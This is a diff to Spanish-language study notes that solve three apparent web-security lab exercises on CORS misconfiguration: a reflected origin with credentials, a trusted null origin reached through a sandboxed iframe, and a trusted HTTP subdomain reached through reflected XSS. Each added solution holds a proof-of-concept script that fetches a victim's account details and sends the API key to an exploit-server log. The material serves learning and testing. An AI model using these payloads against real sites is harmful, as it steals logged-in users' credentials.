@@ -26,8 +26,11 @@ Reflejo del origen con credenciales → confianza en `Origin: null` → confianz
 
 > [!example]- Solución
 > **Aísla:** reflejo del origen → [[CORS - reflejo del origen con credenciales]]
-> `/accountDetails` refleja cualquier `Origin` con `Access-Control-Allow-Credentials: true`. Script en el exploit server:
-> `fetch('https://TARGET/accountDetails',{credentials:'include'}).then(r=>r.text()).then(t=>location='/log?key='+t)`. Entregar a la víctima → roba la API key.
+>
+> 1. `GET /accountDetails` devuelve la API key y responde con `Access-Control-Allow-Credentials: true`. Pruebo mandar un `Origin` arbitrario: el server lo **refleja** en `Access-Control-Allow-Origin`.
+> 2. Reflejo + credenciales = cualquier origen puede leer la respuesta autenticada de la víctima.
+> 3. **PoC** (exploit server): `fetch('https://TARGET/accountDetails',{credentials:'include'}).then(r=>r.text()).then(t=>location='/log?key='+encodeURIComponent(t))`.
+> 4. **Confirma:** entregado a la víctima logueada, su API key llega al log del exploit server.
 
 ^reflejo-origen
 
@@ -35,7 +38,17 @@ Reflejo del origen con credenciales → confianza en `Origin: null` → confianz
 
 > [!example]- Solución
 > **Aísla:** `Origin: null` confiado → [[CORS - reflejo del origen con credenciales]]
-> Solo confía en `null`. Generarlo desde un iframe sandbox: `<iframe sandbox="allow-scripts allow-top-navigation allow-forms" srcdoc="<script>…fetch…</script>">`. El sandbox fuerza `Origin: null`.
+>
+> 1. El server no refleja cualquier origen, pero **sí confía** en `Origin: null` (con credenciales).
+> 2. Genero una petición con `Origin: null` desde un iframe `sandbox`: el sandbox sin `allow-same-origin` fuerza ese origen.
+> 3. **PoC** (exploit server):
+>    ```html
+>    <iframe sandbox="allow-scripts allow-top-navigation allow-forms" srcdoc="<script>
+>      fetch('https://TARGET/accountDetails',{credentials:'include'})
+>        .then(r=>r.text()).then(t=>location='https://EXPLOIT/log?key='+encodeURIComponent(t))
+>    </script>"></iframe>
+>    ```
+> 4. **Confirma:** la API key llega al log.
 
 ^null-origin
 
@@ -43,7 +56,12 @@ Reflejo del origen con credenciales → confianza en `Origin: null` → confianz
 
 > [!example]- Solución
 > **Aísla:** subdominio HTTP confiado → [[CORS - reflejo del origen con credenciales]] + [[XSS - reflejado]]
-> Confía en cualquier subdominio, incluido HTTP. Hallar un XSS reflejado en un subdominio `http://stock.TARGET` e inyectar ahí el script de robo CORS, que sí es un origen confiable.
+>
+> 1. El server confía en **cualquier subdominio**, incluso por HTTP. Un atacante no controla un subdominio… salvo que haya un XSS reflejado en uno.
+> 2. Encuentro un XSS reflejado en `http://stock.TARGET` (p. ej. en el chequeo de stock de producto).
+> 3. Inyecto ahí el script de robo CORS: como corre en un subdominio confiado, el `fetch` con credenciales a la API es aceptado.
+> 4. **PoC:** redirigir a la víctima a `http://stock.TARGET/?productId=<XSS que hace el fetch a /accountDetails y exfiltra>`.
+> 5. **Confirma:** la API key llega al log.
 
 ^protocolo-inseguro
 
